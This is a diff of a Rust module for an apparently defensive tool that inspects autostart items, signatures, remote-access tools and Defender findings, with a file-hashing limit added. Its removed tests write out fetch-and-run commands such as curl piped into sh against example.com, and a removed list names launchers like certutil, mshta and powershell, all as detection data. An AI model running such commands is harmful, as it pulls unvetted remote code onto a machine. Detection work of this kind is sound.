@@ -2,14 +2,15 @@
 //! program that lets a friend help you looks the same as one that somebody put there to watch you. And
 //! this is no virus scanner, so without any sign there can still be something.
 use crate::changes::{Snapshot, now_ms};
+use crate::commands::{Runs, in_file, stem, what_a_shell_runs, what_runs};
 use crate::held;
+use crate::listing::Listing;
 use crate::places::{APP, Places, path_key};
 use crate::secrets::hide;
-use crate::snapshot::list_files;
+use crate::snapshot::{list_files, modified_ms};
 use crate::ssh;
 use crate::system::{ItemKind, Protection, Signature, System, SystemItem, UNKNOWN};
-use crate::system::{accounts::ADMINISTRATOR, expand, has_whole_path, is_in_windows_folder};
-use crate::system::{split_command, still_so, windows_folder};
+use crate::system::{accounts::ADMINISTRATOR, has_whole_path, is_in_windows_folder, still_so};
 use rayon::prelude::*;
 use serde::{Deserialize, Serialize};
 use sha2::{Digest, Sha256};
@@ -17,12 +18,15 @@ use std::cmp::Reverse;
 use std::collections::{BTreeSet, HashMap, HashSet};
 use std::fmt::Write;
 use std::fs;
-use std::io::{ErrorKind, Read};
-use std::path::{Component, Path, PathBuf};
+use std::io::Read;
+use std::path::{Path, PathBuf};
+use std::sync::atomic::{AtomicU64, Ordering};
 
 /// Those that matter most come first.
 #[derive(Debug, Clone, Copy, PartialEq, Eq, PartialOrd, Ord, Serialize, Deserialize)]
 pub enum Kind {
+    /// What you trust was changed while something else was installed. So nothing is left out then.
+    TrustChanged,
     /// Microsoft Defender has found something.
     Harmful,
     /// It says that it has removed or blocked it. Who knows what else came along.
@@ -30,8 +34,6 @@ pub enum Kind {
     DefenderOff,
     /// Microsoft Defender was told not to look there.
     LeftOut,
-    /// What you trust was changed while something else was installed.
-    TrustChanged,
     /// Made to see and use a computer from somewhere else.
     RemoteControl,
     /// Starts by itself, and gets what it runs from the internet or has it scrambled.
@@ -70,20 +72,11 @@ pub struct Start {
     pub signature: Signature,
 }
 
-#[derive(Debug, Clone, PartialEq, Eq)]
-pub enum Runs {
-    /// The program, or the script if the program only runs other things.
-    File(PathBuf),
-    /// It isn't there any more.
-    Missing(PathBuf),
-    /// The whole command.
-    Hidden(String),
-    Unknown,
-}
-
 /// A look at the whole computer.
 pub struct Look {
     pub signs: Vec<Sign>,
+    /// The same before several files of one program became one sign.
+    pub all: Vec<Sign>,
     pub starts: Vec<Start>,
     /// What we couldn't look at.
     pub unread: BTreeSet<ItemKind>,
@@ -91,6 +84,8 @@ pub struct Look {
     pub closed: Vec<PathBuf>,
     /// Whether we could read what Microsoft Defender has found. Always true on other systems.
     pub knows_defender: bool,
+    /// Whether we could read what the scheduled tasks run.
+    pub knows_tasks: bool,
     /// Folders and files that we couldn't open, and disks that would have taken too long.
     pub unreadable: usize,
     pub too_slow: Vec<PathBuf>,
@@ -105,6 +100,11 @@ impl Look {
             .iter()
             .filter(|start| start.is_unclear())
             .count()
+    }
+
+    /// Whether we could look at all kinds of things. Some files that can't be opened are normal.
+    pub fn is_whole(&self) -> bool {
+        self.unread.is_empty() && self.knows_defender && self.knows_tasks
     }
 }
 
@@ -132,20 +132,30 @@ pub fn check(
         || rayon::join(|| system.read(), || system.commands_of_tasks()),
         || list_files(places),
     );
-    let state = state?;
-    // All of them are unclear then.
-    let starts = system.starts(&state, &tasks.unwrap_or_default());
-    let starts = look_into(starts, system);
-    let mut signs: Vec<Sign> = starts.iter().filter_map(sign_of).collect();
+    let (state, limit) = (state?, Limit::default());
+    let knows_tasks = tasks.is_some();
+    // Without that, all of them are unclear.
+    let mut commands = tasks.unwrap_or_default();
+    commands.extend(system.commands_of_services(&state));
+    let starts = look_into(system.starts(&state, &commands), system, &limit, &|_| true);
+    let mut signs: Vec<Sign> = starts
+        .iter()
+        .filter_map(|start| sign_of(start, &limit))
+        .collect();
     let stand_out = files
         .entries
         .par_iter()
         .filter(|(path, _)| stands_out(path));
     let stand_out: Vec<&PathBuf> = stand_out.map(|(path, _)| path).collect();
-    signs.extend(signs_in(&stand_out, system));
+    signs.extend(signs_in(&stand_out, system, &limit));
     signs.extend(state.items.iter().filter_map(installed));
     let you = system.you();
-    let is_you = |item: &&SystemItem| you.iter().any(|you| you.eq_ignore_ascii_case(&item.id));
+    // Elsewhere, `Root` is somebody else than `root`.
+    let is_same = |you: &String, name: &str| match cfg!(windows) {
+        true => you.eq_ignore_ascii_case(name),
+        false => you == name,
+    };
+    let is_you = |item: &&SystemItem| you.iter().any(|you| is_same(you, &item.id));
     let accounts = state
         .items
         .iter()
@@ -164,13 +174,15 @@ pub fn check(
     let events = still_so(events.unwrap_or_default());
     signs.extend(events.into_iter().filter_map(from_defender));
     // Before several signs become one, or what you trust could stand in front of something else.
-    let (known, signs) = signs.into_iter().partition(|sign| is_known(sign));
+    let (known, all): (Vec<Sign>, _) = signs.into_iter().partition(|sign| is_known(sign));
     let look = Look {
-        signs: tidy(signs),
+        signs: tidy(Vec::clone(&all)),
+        all,
         starts,
         unread: state.unread,
         closed,
         knows_defender,
+        knows_tasks,
         unreadable: files.unreadable.len(),
         too_slow: files.too_slow,
         is_admin: system.is_admin(),
@@ -178,20 +190,33 @@ pub fn check(
     Ok((look, tidy(known)))
 }
 
+/// What wasn't there before an install.
+pub struct New {
+    pub signs: Vec<Sign>,
+    /// Names of what starts by itself since then, if we couldn't tell what it runs or who has signed that.
+    pub unclear: Vec<String>,
+}
+
 /// The signs that weren't there before an install. New keys for SSH have their own place in a receipt.
-pub fn since(
-    before: &Snapshot,
-    after: &Snapshot,
-    started_ms: i64,
-    system: &dyn System,
-) -> Vec<Sign> {
+pub fn since(before: &Snapshot, after: &Snapshot, started_ms: i64, system: &dyn System) -> New {
     let mut skip = &before.system.unread | &after.system.unread;
     if before.admin != after.admin {
         // Windows shows some tasks to administrators only.
         skip.insert(ItemKind::ScheduledTask);
     }
+    let changed = match before.files.entries.is_empty() {
+        // If only the settings were looked at, all files would be new.
+        true => HashSet::new(),
+        false => {
+            let (_, changed) = Listing::compare(&before.files.entries, &after.files.entries);
+            let changed = changed.into_iter();
+            changed.map(|(path, ..)| path_key(path)).collect()
+        }
+    };
+    let limit = Limit::default();
     let news = News {
         shots: [before, after],
+        changed,
         known: before
             .system
             .items
@@ -210,15 +235,27 @@ pub fn since(
     let is_file = |item: &SystemItem| {
         cfg!(windows) && item.kind == ItemKind::Startup && has_whole_path(&item.id)
     };
-    let starts = starts.filter(|item| match is_file(item) {
+    let starts = starts.filter(|item| is_file(item) || !skip.contains(&item.kind));
+    let (new, old): (Vec<_>, Vec<_>) = starts.partition(|item| match is_file(item) {
         true => news.is_new_file(Path::new(&item.id)),
         false => new.contains(&(item.kind, item.id.as_str())),
     });
-    let starts = look_into(starts.collect(), system);
-    let mut signs: Vec<Sign> = starts.iter().filter_map(sign_of).collect();
+    let mut starts = look_into(new, system, &limit, &|_| true);
+    // What starts by itself for a long time can have got another program.
+    let is_other = |runs: &Runs| matches!(runs, Runs::File(file) if news.is_new_file(file));
+    starts.extend(look_into(old, system, &limit, &is_other));
+    let mut signs = Vec::new();
+    let mut unclear = BTreeSet::new();
+    for start in &starts {
+        match sign_of(start, &limit) {
+            Some(sign) => signs.push(sign),
+            None if start.is_unclear() => drop(unclear.insert(hide(short_name(&start.item)))),
+            None => {}
+        }
+    }
     let files = after.files.entries.par_iter().map(|(path, _)| path);
     let files = files.filter(|path| stands_out(path) && news.is_new_file(path));
-    signs.extend(signs_in(&files.collect::<Vec<_>>(), system));
+    signs.extend(signs_in(&files.collect::<Vec<_>>(), system, &limit));
     signs.extend(new_items().filter_map(installed));
     let accounts = new_items().filter(|item| item.kind == ItemKind::Account);
     signs.extend(accounts.map(can_sign_in));
@@ -227,12 +264,17 @@ pub fn since(
         eprintln!("{APP}: couldn't find out whether Microsoft Defender has found something");
     }
     signs.extend(events.into_iter().flatten().filter_map(from_defender));
-    tidy(signs)
+    New {
+        signs: tidy(signs),
+        unclear: unclear.into_iter().collect(),
+    }
 }
 
 struct News<'a> {
     /// The computer before and after.
     shots: [&'a Snapshot; 2],
+    /// Files that are new or not the same any more.
+    changed: HashSet<String>,
     /// What the first look knows about each item.
     known: HashMap<(ItemKind, &'a str), &'a str>,
     system: &'a dyn System,
@@ -241,13 +283,15 @@ struct News<'a> {
 impl News<'_> {
     fn is_new(&self, item: &SystemItem) -> bool {
         let [before, after] = self.shots;
+        // Older versions didn't write that down.
+        let [old, new] = [before, after].map(|shot| shot.tasks.get(&item.id));
+        let is_unknown = [old, new]
+            .iter()
+            .any(|commands| commands.is_none_or(|commands| commands.contains(UNKNOWN)));
+        let runs_other = !is_unknown && old != new;
         match self.known.get(&(item.kind, item.id.as_str())) {
             None => before.system.looked_for(item),
-            Some(_) if item.kind == ItemKind::ScheduledTask => {
-                // Older versions didn't write down what a task runs.
-                let [old, new] = [before, after].map(|shot| shot.tasks.get(&item.id));
-                old.is_some() && new.is_some() && old != new
-            }
+            Some(_) if runs_other => true,
             // It is all in a file then.
             Some(value) if value.is_empty() && item.value.is_empty() => {
                 let files = files_of(item, self.system);
@@ -259,14 +303,12 @@ impl News<'_> {
 
     /// Also if it has another size or date now.
     fn is_new_file(&self, path: &Path) -> bool {
-        let [before, after] = self.shots.map(|shot| shot.files.entries.get(path));
-        // If only the settings were looked at, all files would be new.
-        !self.shots[0].files.entries.is_empty() && after.is_some() && before != after
+        self.changed.contains(&path_key(path))
     }
 }
 
 /// One sign for each thing, those that matter most first.
-fn tidy(mut signs: Vec<Sign>) -> Vec<Sign> {
+pub fn tidy(mut signs: Vec<Sign>) -> Vec<Sign> {
     signs.sort();
     let mut seen: BTreeSet<[Option<String>; 4]> = BTreeSet::new();
     let mut tools: BTreeSet<String> = BTreeSet::new();
@@ -291,10 +333,72 @@ fn tidy(mut signs: Vec<Sign>) -> Vec<Sign> {
     signs
 }
 
-fn look_into(items: Vec<SystemItem>, system: &dyn System) -> Vec<Start> {
+/// Reading what others have put there must not take forever.
+#[derive(Default)]
+struct Limit {
+    read: AtomicU64,
+}
+
+impl Limit {
+    const OF_ONE: u64 = 1 << 30;
+    const OF_ALL: u64 = 4 << 30;
+
+    /// Whether there is time for one more file.
+    fn has_time_for(&self, length: u64) -> bool {
+        length <= Limit::OF_ONE
+            && self.read.fetch_add(length, Ordering::Relaxed) + length <= Limit::OF_ALL
+    }
+
+    fn signature(&self, file: &Path, system: &dyn System) -> Signature {
+        let length = fs::metadata(file).map_or(0, |data| data.len());
+        match self.has_time_for(length) {
+            true => system.signature(file),
+            false => Signature::Unknown,
+        }
+    }
+
+    /// Tells this file from another one in the same place. An app of macOS is a folder, and what runs is
+    /// in it.
+    fn mark(&self, path: &Path) -> Option<String> {
+        const MOST_FILES: usize = 100;
+        if !path.is_dir() {
+            return self.mark_of_file(path);
+        }
+        let files = fs::read_dir(path.join("Contents/MacOS")).ok()?;
+        let files = files.map(|file| Some(file.ok()?.path()));
+        let mut files: Vec<PathBuf> = files.take(MOST_FILES).collect::<Option<_>>()?;
+        files.sort();
+        let marks: Option<Vec<String>> = files.iter().map(|file| self.mark_of_file(file)).collect();
+        marks.map(|marks| mark_of(marks.concat().as_bytes()))
+    }
+
+    fn mark_of_file(&self, path: &Path) -> Option<String> {
+        let mut file = held::open_plain(path).ok()?;
+        let data = file.metadata().ok()?;
+        if !self.has_time_for(data.len()) {
+            return Some(format!("{} {}", data.len(), modified_ms(&data)));
+        }
+        let (mut all, mut part) = (Sha256::new(), vec![0; 1 << 16]);
+        loop {
+            match file.read(&mut part).ok()? {
+                0 => return Some(in_letters(&all.finalize())),
+                length => all.update(&part[..length]),
+            }
+        }
+    }
+}
+
+/// Only those of which `is_wanted` says so.
+fn look_into(
+    items: Vec<SystemItem>,
+    system: &dyn System,
+    limit: &Limit,
+    is_wanted: &(dyn Fn(&Runs) -> bool + Sync),
+) -> Vec<Start> {
     // Each command is one of its own.
     let all = items.into_par_iter().flat_map_iter(|item| {
         let all = what_starts(&item, system).into_iter();
+        let all = all.filter(|runs| is_wanted(runs));
         all.map(move |runs| (item.clone(), runs))
     });
     let (items, runs): (Vec<SystemItem>, Vec<Runs>) = all.unzip();
@@ -307,7 +411,7 @@ fn look_into(items: Vec<SystemItem>, system: &dyn System) -> Vec<Start> {
         .collect();
     let signed = files
         .into_par_iter()
-        .map(|file| (file.clone(), system.signature(file)));
+        .map(|file| (file.clone(), limit.signature(file, system)));
     let signed: HashMap<PathBuf, Signature> = signed.collect();
     let start = |(item, runs): (SystemItem, Runs)| {
         let signature = match &runs {
@@ -323,17 +427,17 @@ fn look_into(items: Vec<SystemItem>, system: &dyn System) -> Vec<Start> {
     items.into_iter().zip(runs).map(start).collect()
 }
 
-fn signs_in(files: &[&PathBuf], system: &dyn System) -> Vec<Sign> {
+fn signs_in(files: &[&PathBuf], system: &dyn System, limit: &Limit) -> Vec<Sign> {
     let signs = files
         .par_iter()
-        .filter_map(|file| about(file, &system.signature(file), None));
+        .filter_map(|file| about(file, &limit.signature(file, system), None, limit));
     signs.collect()
 }
 
-fn sign_of(start: &Start) -> Option<Sign> {
+fn sign_of(start: &Start, limit: &Limit) -> Option<Sign> {
     let name = short_name(&start.item);
     match &start.runs {
-        Runs::File(file) => about(file, &start.signature, Some(name)),
+        Runs::File(file) => about(file, &start.signature, Some(name), limit),
         Runs::Hidden(command) => Some(Sign {
             kind: Kind::Hidden,
             name: hide(name),
@@ -353,7 +457,12 @@ fn sign_of(start: &Start) -> Option<Sign> {
 }
 
 /// `starts_as` is there if it starts by itself.
-fn about(file: &Path, signature: &Signature, starts_as: Option<&str>) -> Option<Sign> {
+fn about(
+    file: &Path,
+    signature: &Signature,
+    starts_as: Option<&str>,
+    limit: &Limit,
+) -> Option<Sign> {
     let name = file.file_name()?.to_string_lossy();
     let signer = match signature {
         Signature::By(name) => Some(name.clone()),
@@ -378,7 +487,7 @@ fn about(file: &Path, signature: &Signature, starts_as: Option<&str>) -> Option<
         name,
         place: file.to_string_lossy().into_owned(),
         mark: if signer.is_none() {
-            mark_of_file(file)
+            limit.mark(file)
         } else {
             None
         },
@@ -473,7 +582,7 @@ impl Sign {
 
 /// What people can find it by.
 pub fn short_name(item: &SystemItem) -> &str {
-    if item.id.contains("cron ") {
+    if item.is_of_cron() {
         return &item.id;
     }
     let name = item.id.strip_prefix("user:").unwrap_or(&item.id);
@@ -484,26 +593,6 @@ pub fn short_name(item: &SystemItem) -> &str {
 
 pub fn mark_of(bytes: &[u8]) -> String {
     in_letters(&Sha256::digest(bytes))
-}
-
-/// Of a huge one, the beginning and the length have to do.
-fn mark_of_file(path: &Path) -> Option<String> {
-    const MOST: u64 = 1 << 30;
-    let file = held::open_plain(path).ok()?;
-    let length = file.metadata().ok()?.len();
-    let (mut file, mut all) = (file.take(MOST), Sha256::new());
-    let mut part = vec![0; 1 << 16];
-    loop {
-        match file.read(&mut part).ok()? {
-            0 => break,
-            length => all.update(&part[..length]),
-        }
-    }
-    let mark = in_letters(&all.finalize());
-    Some(match length > MOST {
-        true => format!("{mark} {length}"),
-        false => mark,
-    })
 }
 
 fn in_letters(bytes: &[u8]) -> String {
@@ -585,8 +674,10 @@ fn remote_tool(name: &str) -> Option<&'static str> {
     };
     let is_it = |part: &str| {
         let mut tools = REMOTE_TOOLS.iter();
-        // `Radmin VPN` and `RealVNC Viewer` let nobody in.
-        let is_other = |rest: &str| ["viewer", "vpn"].iter().any(|end| rest.contains(end));
+        // `Radmin VPN` and `RealVNC Viewer` let nobody in, and `SimpleHelper` isn't SimpleHelp.
+        let is_other = |rest: &str| {
+            rest.starts_with("er") || ["viewer", "vpn"].iter().any(|end| rest.contains(end))
+        };
         let is_one = |start: &&str| {
             let rest = part.strip_prefix(*start);
             rest.is_some_and(|rest| !is_other(rest))
@@ -667,80 +758,26 @@ fn stands_out(file: &Path) -> bool {
             || remote_tool(&file.file_name().unwrap_or_default().to_string_lossy()).is_some())
 }
 
-fn stem(file: &Path) -> String {
-    let name = file.file_stem().unwrap_or_default().to_string_lossy();
-    name.to_lowercase()
-}
-
-/// These run something else. Whose signature they have says nothing about that. Without the number that
-/// some have at the end.
-const RUN_OTHERS: &[&str] = &[
-    "ash",
-    "autohotkey",
-    "autoit",
-    "bash",
-    "bitsadmin",
-    "bun",
-    "certutil",
-    "cmd",
-    "conhost",
-    "cscript",
-    "dash",
-    "deno",
-    "env",
-    "fish",
-    "forfiles",
-    "installutil",
-    "java",
-    "javaw",
-    "ksh",
-    "msbuild",
-    "mshta",
-    "msiexec",
-    "node",
-    "nohup",
-    "osascript",
-    "perl",
-    "php",
-    "powershell",
-    "pwsh",
-    "py",
-    "python",
-    "pythonw",
-    "pyw",
-    "regsvr",
-    "ruby",
-    "rundll",
-    "sh",
-    "wscript",
-    "zsh",
-];
-
-fn runs_others(program: &Path) -> bool {
-    let name = stem(program);
-    let name = name.trim_end_matches(|c: char| c.is_ascii_digit() || c == '.');
-    RUN_OTHERS.contains(&name)
-}
-
-/// Nobody writes a command this long.
-const MOST_LETTERS: usize = 8192;
 /// More than this of a command isn't kept.
 const MOST_SHOWN: usize = 1000;
 
-/// One for each command, and at least one.
+/// One for each command, and at least one, unless it is turned off.
 fn what_starts(item: &SystemItem, system: &dyn System) -> Vec<Runs> {
     if item.value == UNKNOWN {
         return vec![Runs::Unknown];
     }
     if !item.value.is_empty() {
-        return vec![what_runs(&item.value)];
+        return match item.is_of_cron() {
+            true => what_a_shell_runs(&item.value),
+            false => what_runs(&item.value),
+        };
     }
-    let files = files_of(item, system).into_iter();
-    let mut all: Vec<Runs> = files
-        .filter_map(|file| text_of(&file))
-        .flat_map(|text| commands_in(&text))
-        .map(|command| what_runs(&command))
-        .collect();
+    let files = files_of(item, system);
+    let is_off = |file: &PathBuf| fs::read_link(file).is_ok_and(|to| to == Path::new("/dev/null"));
+    if files.iter().any(is_off) {
+        return Vec::new();
+    }
+    let mut all: Vec<Runs> = files.iter().flat_map(|file| in_file(file)).collect();
     if all.is_empty() {
         all.push(Runs::Unknown);
     }
@@ -756,256 +793,11 @@ fn files_of(item: &SystemItem, system: &dyn System) -> Vec<PathBuf> {
     }
 }
 
-fn text_of(file: &Path) -> Option<String> {
-    let bytes = held::read_plain(file, 1 << 20).ok()?;
-    // A second way to write such a file, which only a program of macOS can read.
-    if cfg!(target_os = "macos") && bytes.starts_with(b"bplist") {
-        let done = std::process::Command::new("/usr/bin/plutil")
-            .args(["-convert", "xml1", "-o", "-", "--"])
-            .arg(file)
-            .output();
-        return String::from_utf8(done.ok()?.stdout).ok();
-    }
-    String::from_utf8(bytes).ok()
-}
-
-/// What a file for launchd or systemd starts.
-fn commands_in(text: &str) -> Vec<String> {
-    let one = command_of_launchd(text).into_iter();
-    one.chain(commands_of_systemd(text)).collect()
-}
-
-fn commands_of_systemd(text: &str) -> Vec<String> {
-    const RUN: [&str; 4] = [
-        "ExecStart",
-        "ExecStartPre",
-        "ExecStartPost",
-        "ExecCondition",
-    ];
-    // A line can go on in the next one.
-    let text = text.replace("\\\r\n", " ").replace("\\\n", " ");
-    let lines = text.lines().filter_map(|line| line.split_once('='));
-    let commands = lines.filter(|(key, _)| RUN.contains(&key.trim()));
-    let commands = commands.map(|(_, command)| {
-        let command = command.trim();
-        command.trim_start_matches(['-', '@', '+', '!', ':', '|'])
-    });
-    commands
-        .filter(|command| !command.is_empty())
-        .map(str::to_string)
-        .collect()
-}
-
-/// `Program` is what runs, and `ProgramArguments` begins with the name that it is given.
-fn command_of_launchd(text: &str) -> Option<String> {
-    let after = |key: &str| Some(text.split_once(&format!("<key>{key}</key>"))?.1);
-    let words = |part: &str| -> Vec<String> {
-        let words = part.split("<string>").skip(1);
-        let words = words.map(|word| word.split("</string>").next().unwrap_or_default());
-        words
-            .map(|word| {
-                let word = word.replace("&lt;", "<").replace("&gt;", ">");
-                word.replace("&quot;", "\"").replace("&amp;", "&")
-            })
-            .collect()
-    };
-    let program = after("Program").and_then(|rest| words(rest).into_iter().next());
-    let all = after("ProgramArguments").and_then(|rest| rest.split("</array>").next());
-    let mut all = all.map(words).unwrap_or_default();
-    match program {
-        Some(program) if all.is_empty() => all.push(program),
-        Some(program) => all[0] = program,
-        None => {}
-    }
-    let quoted = |word: &String| match word.contains(char::is_whitespace) {
-        true => format!("\"{word}\""),
-        false => word.clone(),
-    };
-    (!all.is_empty()).then(|| all.iter().map(quoted).collect::<Vec<_>>().join(" "))
-}
-
-fn what_runs(command: &str) -> Runs {
-    if command.len() > MOST_LETTERS {
-        return Runs::Hidden(command.into());
-    }
-    let whole = expand(command);
-    // Longer ways to write the same path.
-    let root = if cfg!(windows) { "" } else { "/" };
-    let plain = whole
-        .replace(r"\\?\", "")
-        .replace(r"\??\", "")
-        .replace("file:///", root);
-    let plain = plain.trim();
-    if is_piped_into_a_shell(plain) {
-        return Runs::Hidden(whole);
-    }
-    let (found, program, rest) = first_program(plain);
-    if runs_others(found.as_deref().unwrap_or(Path::new(&program))) && !rest.is_empty() {
-        return match file_in(&rest) {
-            Some(file) => Runs::File(file),
-            None if rest.contains("://") || has_scrambled_text(&rest) => Runs::Hidden(whole),
-            None => Runs::Unknown,
-        };
-    }
-    match found {
-        Some(file) => Runs::File(file),
-        None if is_missing(&program) => Runs::Missing(program.into()),
-        None => Runs::Unknown,
-    }
-}
-
-/// Not being allowed to look isn't the same.
-fn is_missing(program: &str) -> bool {
-    let is_gone = |path: &Path| {
-        let error = fs::metadata(path).err().map(|error| error.kind());
-        [ErrorKind::NotFound, ErrorKind::NotADirectory]
-            .map(Some)
-            .contains(&error)
-    };
-    has_whole_path(program) && !is_on_a_network(program) && is_gone(&without_dots(program))
-}
-
-/// The file that this starts, what the command calls it, and the rest. Without quotes, a path with
-/// spaces can end at any of them, and Windows takes the first one that is there.
-fn first_program(command: &str) -> (Option<PathBuf>, String, String) {
-    if let Some(after) = command.strip_prefix('"') {
-        let (program, rest) = after.split_once('"').unwrap_or((after, ""));
-        return (there(program), program.into(), rest.trim().into());
-    }
-    let most = if has_path(command) { 20 } else { 1 };
-    let ends = command.match_indices(char::is_whitespace).map(|(at, _)| at);
-    for end in ends.chain([command.len()]).take(most) {
-        if let Some(file) = there(&command[..end]) {
-            let rest = command[end..].trim();
-            return (Some(file), command[..end].into(), rest.into());
-        }
-    }
-    let (program, rest) = split_command(command);
-    (None, program, rest)
-}
-
-fn has_path(command: &str) -> bool {
-    has_whole_path(command) || is_in_windows_folder(command)
-}
-
-/// The first file that these words name, except for programs that only run others or get something from
-/// the internet.
-fn file_in(words: &str) -> Option<PathBuf> {
-    /// Looking for each word takes a moment.
-    const MOST_WORDS: usize = 100;
-    let ends_word = |c: char| c.is_whitespace() || ",;()=&".contains(c);
-    let is_other = |file: &PathBuf| !runs_others(file) && !["curl", "wget"].contains(&&*stem(file));
-    let mut left = MOST_WORDS;
-    for piece in words.split(['"', '\'']) {
-        let starts = piece.char_indices().filter(|(at, letter)| {
-            let before = piece[..*at].chars().next_back();
-            !ends_word(*letter) && before.is_none_or(ends_word)
-        });
-        for (start, _) in starts {
-            let rest = &piece[start..];
-            let word = rest.split(ends_word).next().unwrap_or_default();
-            // `timeout` is also the name of a program, but nobody means that one here.
-            if !has_path(rest) && Path::new(word).extension().is_none() {
-                continue;
-            }
-            left = left.checked_sub(1)?;
-            let ends = rest.char_indices().filter(|(_, letter)| ends_word(*letter));
-            let most = if has_whole_path(rest) { 12 } else { 1 };
-            let ends = ends.map(|(at, _)| at).chain([rest.len()]).take(most);
-            let mut files = ends.filter_map(|end| there(&rest[..end]));
-            if let Some(file) = files.find(is_other) {
-                return Some(file);
-            }
-        }
-    }
-    None
-}
-
-/// Only looking could take long there.
-fn is_on_a_network(path: &str) -> bool {
-    path.starts_with(r"\\") || path.starts_with("//")
-}
-
-/// Windows takes the way back before it looks, so `C:\Nothing\..\x.exe` is `C:\x.exe`.
-fn without_dots(path: &str) -> PathBuf {
-    if !cfg!(windows) {
-        return path.into();
-    }
-    let mut plain = PathBuf::new();
-    for part in Path::new(path).components() {
-        match part {
-            Component::ParentDir => {
-                plain.pop();
-            }
-            _ => plain.push(part),
-        }
-    }
-    plain
-}
-
-/// The whole path of this file, if it exists. Windows writes many of its own without the first part, and
-/// also finds a program without its ending.
-fn there(text: &str) -> Option<PathBuf> {
-    let text = text.trim();
-    if text.is_empty() || is_on_a_network(text) {
-        return None;
-    }
-    let find = |file: PathBuf| {
-        let with_ending = (cfg!(windows) && file.extension().is_none())
-            .then(|| PathBuf::from(format!("{}.exe", file.display())));
-        let mut files = [Some(file), with_ending].into_iter().flatten();
-        files.find(|file| file.is_absolute() && file.is_file())
-    };
-    if has_whole_path(text) {
-        return find(without_dots(text));
-    }
-    let windows = PathBuf::from(windows_folder());
-    if is_in_windows_folder(text) {
-        let below = text.trim_start_matches('\\');
-        let below = match below.get(..11) {
-            Some(start) if start.eq_ignore_ascii_case(r"systemroot\") => &below[11..],
-            _ => below,
-        };
-        return find(windows.join(below));
-    }
-    if text.contains(['/', '\\']) {
-        return None;
-    }
-    let path = std::env::var_os("PATH").unwrap_or_default();
-    let mut folders = [windows.join("System32"), windows]
-        .into_iter()
-        .chain(std::env::split_paths(&path));
-    folders.find_map(|folder| find(folder.join(text)))
-}
-
-/// Whether something from the internet goes right into a program that runs it.
-fn is_piped_into_a_shell(command: &str) -> bool {
-    let is_shell = |part: &str| {
-        // As in `| env bash`, and with a path that has spaces in it.
-        let mut words = part.split_whitespace().take(4);
-        words.any(|word| runs_others(Path::new(word.trim_matches(['"', '\'', '(', ')']))))
-    };
-    let (mut has_address, mut parts) = (false, command.split('|'));
-    parts.any(|part| {
-        let is_one = has_address && is_shell(part);
-        has_address |= part.contains("://");
-        is_one
-    })
-}
-
-/// Nobody writes words this long, but text that was made unreadable looks like it.
-fn has_scrambled_text(words: &str) -> bool {
-    const LONG: usize = 60;
-    let is_letter = |c: char| c.is_ascii_alphanumeric() || "+/=".contains(c);
-    words
-        .split(|c| !is_letter(c))
-        .any(|word| word.len() >= LONG && !word.starts_with('/'))
-}
-
 #[cfg(test)]
 mod tests {
     use super::*;
     use crate::system::accounts::account;
+    use crate::system::windows_folder;
     use crate::test_pc::Pc;
 
     fn item(kind: ItemKind, id: &str, value: &str) -> SystemItem {
@@ -1119,6 +911,8 @@ mod tests {
             ("RealVNC Server", Some("VNC")),
             ("Radmin Server 3.5", Some("Radmin")),
             // These only look at another computer, or have nothing to do with it.
+            ("SimpleHelp Remote Access", Some("SimpleHelp")),
+            ("SimpleHelper.exe", None),
             ("RealVNC Viewer 7", None),
             ("tigervnc-viewer", None),
             ("tigervnc-common", None),
@@ -1155,64 +949,6 @@ mod tests {
     }
 
     #[test]
-    fn looks_at_the_script_and_not_at_what_runs_it() {
-        let pc = Pc::new();
-        for shell in ["powershell.exe", "node.exe", "cmd.exe"] {
-            pc.write(&format!("programs/{shell}"), "x");
-        }
-        pc.write("home/my files/a job.ps1", "x");
-        pc.write("home/x/job.js", "x");
-        let path = |name: &str| pc.path(name).display().to_string();
-        let (script, js) = (path("home/my files/a job.ps1"), path("home/x/job.js"));
-        let [powershell, node, cmd] =
-            ["powershell", "node", "cmd"].map(|name| path(&format!("programs/{name}.exe")));
-        for (command, file) in [
-            (format!("\"{powershell}\" -File \"{script}\""), &script),
-            (
-                format!("{powershell} -Command \"& '{script}' -x\""),
-                &script,
-            ),
-            (format!("{powershell} -File {script} -x"), &script),
-            (format!("\"{node}\" {js} --to https://example.com"), &js),
-            (format!("{cmd} /c start \"\" \"{node}\" \"{js}\""), &js),
-            (format!("{cmd} /c {node} --x={js}"), &js),
-            (format!("\"{node}\""), &node),
-            (format!("\"{js}\" x"), &js),
-        ] {
-            assert_eq!(what_runs(&command), Runs::File(file.into()), "{command}");
-        }
-        let inside = format!("\"{node}\" --version");
-        for unknown in [
-            "no-such-thing-at-all --x",
-            r"\\server\share\x.exe",
-            "",
-            &inside,
-        ] {
-            assert_eq!(what_runs(unknown), Runs::Unknown, "{unknown}");
-        }
-    }
-
-    /// Someone who wants to hide would write it in one of these ways.
-    #[test]
-    #[cfg(windows)]
-    fn other_ways_to_write_a_path_lead_to_the_same_file() {
-        let pc = Pc::new();
-        pc.write("home/.demo/demo.exe", "x");
-        let file = pc.path("home/.demo/demo.exe");
-        let path = file.display().to_string();
-        let (folder, _) = path.split_once(r"\.demo").unwrap();
-        for way in [
-            format!(r"\\?\{path}"),
-            format!(r"\??\{path} -x"),
-            format!(r"{folder}\nothing\..\.demo\demo.exe"),
-            format!("\"{folder}\\.demo\\demo\" -x"),
-            format!(r"{folder}\.demo\demo -x"),
-        ] {
-            assert_eq!(what_runs(&way), Runs::File(file.clone()), "{way}");
-        }
-    }
-
-    #[test]
     fn what_we_cannot_judge_is_counted() {
         let pc = Pc::new();
         pc.starts("Good", "home/.good/good.exe", Some("Good Inc."));
@@ -1226,86 +962,15 @@ mod tests {
         assert_eq!((look.unreadable, look.is_admin), (0, true));
     }
 
-    /// An installer could keep us busy until its receipt is lost.
     #[test]
-    fn a_long_command_takes_no_time() {
-        let words = "a.b ".repeat(2000);
-        let start = std::time::Instant::now();
-        for command in [
-            format!("{words}{words}"),
-            words.clone(),
-            format!("node {words}"),
-            format!("C:/{words}"),
-            format!("/{words}"),
-        ] {
-            what_runs(&command);
-        }
-        assert!(start.elapsed().as_secs() < 5, "{:?}", start.elapsed());
-        let long = Runs::Hidden(format!("{words}{words}"));
-        assert_eq!(what_runs(&format!("{words}{words}")), long);
-    }
-
-    #[test]
-    fn a_command_with_an_address_or_scrambled_text_and_no_file_is_a_sign() {
-        let long = "QUJD".repeat(20);
-        for hidden in [
-            "curl -fsSL https://example.com/x | sh",
-            "/bin/sh -c \"curl -fsSL https://example.com/x | bash\"",
-            "node --import https://example.com/x",
-            &format!("node --text {long}"),
-            // Both are also names of programs.
-            "node curl https://example.com/x",
